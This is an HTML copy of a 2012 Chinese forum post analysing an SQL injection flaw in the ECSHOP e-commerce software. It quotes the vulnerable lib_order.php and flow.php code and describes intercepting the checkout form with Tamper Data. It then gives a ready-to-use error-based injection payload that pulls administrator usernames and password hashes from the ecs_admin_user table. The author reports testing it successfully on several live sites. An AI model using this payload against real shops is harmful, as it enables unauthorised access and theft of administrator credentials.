@@ -1,0 +1,215 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>关于ECSHOP新的注入漏洞的分析</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>关于ECSHOP新的注入漏洞的分析</h1>
+
+<div class="meta">
+
+作者：suniteboy
+
+<br>
+
+发布时间：2012-12-26 23:45:22
+
+<br>
+
+浏览：7467
+
+&nbsp;&nbsp;
+
+评论：48
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">关于ECSHOP新的注入漏洞的分析</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-12-26 23:45:22</span>
+<span class="meta_comments"><a href="articles-21399.html#comments">48</a></span>
+                        <span class="meta_author"><a href="members-profile-4554.html" title="suniteboy" rel="author" class="article-meta-data"><i class="fa fa-user"></i>suniteboy</a></span>
+                        <span class="meta_eyes">7467</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+刚才看了版主大大发了EC新洞。测试了几个站都成功了，看帖子里有人说有些站没有province怎么办，然后我就去读一下代码，看看具体漏洞出在哪里<br>
+<br>
+找了一下，<br>
+<br>
+发现问题出现在lib_order.php这个文件里的<br>
+function available_shipping_list($region_id_list)函数里<div id="code0"><pre><code class="php">function available_shipping_list<br>
+<br>
+($region_id_list)<br>
+{<br>
+&nbsp; &nbsp; $sql = 'SELECT s.shipping_id, s.shipping_code, s.shipping_name, ' .<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 's.shipping_desc, s.insure, <br>
+<br>
+s.support_cod, a.configure ' .<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'FROM ' . $GLOBALS['ecs']-&gt;table('shipping') . ' AS s, ' .<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $GLOBALS['ecs']-&gt;table<br>
+<br>
+('shipping_area') . ' AS a, ' .<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $GLOBALS['ecs']-&gt;table('area_region') . ' AS r ' .<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'WHERE r.region_id ' . <br>
+<br>
+db_create_in($region_id_list) .&nbsp; &nbsp;//这里$region_id_list没有过滤的，直接带入<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;' AND r.shipping_area_id = a.shipping_area_id AND <br>
+<br>
+a.shipping_id = s.shipping_id AND s.enabled = 1 ORDER BY s.shipping_order';<br>
+<br>
+&nbsp; &nbsp; return $GLOBALS['db']-&gt;getAll($sql);<br>
+}</code></pre></div>然后我们来看看<br>
+<br>
+flow.php里调用的这个函数<div id="code1"><pre><code class="php"> /*<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;* 保存收货人信息<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;*/<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$consignee = array(<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'address_id'&nbsp; &nbsp; =&gt; empty<br>
+<br>
+($_POST['address_id']) ? 0&nbsp;&nbsp;: intval($_POST['address_id']),<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'consignee'&nbsp; &nbsp;&nbsp;&nbsp;=&gt; empty($_POST['consignee'])&nbsp;&nbsp;? '' : trim($_POST<br>
+<br>
+['consignee']),<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'country'&nbsp; &nbsp;&nbsp; &nbsp; =&gt; empty($_POST['country'])&nbsp; &nbsp; ? '' : $_POST['country'],&nbsp; &nbsp;&nbsp; &nbsp;//这里country,province,city都是直接没有任何过滤的<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'province'&nbsp; &nbsp;&nbsp; &nbsp;=&gt; empty($_POST['province'])&nbsp; &nbsp;? '' : $_POST['province'],<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'city'&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; =&gt; empty($_POST<br>
+<br>
+['city'])&nbsp; &nbsp;&nbsp; &nbsp; ? '' : $_POST['city'],<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'district'&nbsp; &nbsp;&nbsp; &nbsp;=&gt; empty($_POST['district'])&nbsp; &nbsp;? '' : $_POST['district'],<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'email'&nbsp;&nbsp;<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp; =&gt; empty($_POST['email'])&nbsp; &nbsp;&nbsp; &nbsp;? '' : $_POST['email'],<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'address'&nbsp; &nbsp;&nbsp; &nbsp; =&gt; empty($_POST['address'])&nbsp; &nbsp; ? '' : $_POST<br>
+<br>
+['address'],<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'zipcode'&nbsp; &nbsp;&nbsp; &nbsp; =&gt; empty($_POST['zipcode'])&nbsp; &nbsp; ? '' : make_semiangle(trim($_POST['zipcode'])),<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'tel'&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+<br>
+&nbsp;&nbsp;=&gt; empty($_POST['tel'])&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;? '' : make_semiangle(trim($_POST['tel'])),<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'mobile'&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;=&gt; empty($_POST['mobile'])&nbsp; &nbsp;&nbsp;&nbsp;? '' : <br>
+<br>
+make_semiangle(trim($_POST['mobile'])),<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'sign_building' =&gt; empty($_POST['sign_building']) ? '' : $_POST['sign_building'],<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+<br>
+'best_time'&nbsp; &nbsp;&nbsp;&nbsp;=&gt; empty($_POST['best_time'])&nbsp;&nbsp;? '' : $_POST['best_time'],<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;);</code></pre></div><div id="code2"><pre><code class="php">/* 取得配送列表 */<br>
+&nbsp; &nbsp; $region&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+<br>
+= array($consignee['country'], $consignee['province'], $consignee['city'], $consignee['district']);<br>
+//这里直接调用$consignee['country'], $consignee['province'], $consignee['city'], $consignee['district'] 进入函数available_shipping_list说明呢，这个注入可以改变'country','province','city','district'的任意值都可以成功的。<br>
+&nbsp; &nbsp; $shipping_list&nbsp; &nbsp;&nbsp;&nbsp;= available_shipping_list($region);</code></pre></div>接下来是实际测试<br>
+<br>
+环节。<br>
+准备工具firefox,tamper data<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1212/1212262333d3d73c94879fe5d3.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1212/1212262333d3d73c94879fe5d3.jpg" class="size-full visible animated" width="480px"></a></div><br>
+进行到这一步，开启tamper data<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1212/1212262342879197ed953743d1.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1212/1212262342879197ed953743d1.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1212/1212262342a0fede62b7cfdf86.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1212/1212262342a0fede62b7cfdf86.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+提示，任意修改 'country','province','city','district'这个4个变量为：<div id="code3"><pre><code class="php">3') and (select 1 from(select count(*),concat((select (select (SELECT concat(user_name,0x7c,password) FROM ecs_admin_user limit 0,1)) from information_schema.tables limit 0,1),floor(rand(0)*2))x from information_schema.tables group by x)a) and 1=1 #</code></pre></div>均可达到效果<br>
+<br>
+如果这4个变量都没有，可以尝试一下在tamper data里添加任意一个变量测试<br>
+Y35U大大的原帖<br>
+<a href="https://www.t00ls.com/redirect-21332.html#lastpost" target="_blank">https://www.t00ls.com/redirect-21332.html#lastpost</a></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4554.html"><span>suniteboy</span></a><span class="posts">11篇文章</span><span class="posts">228篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
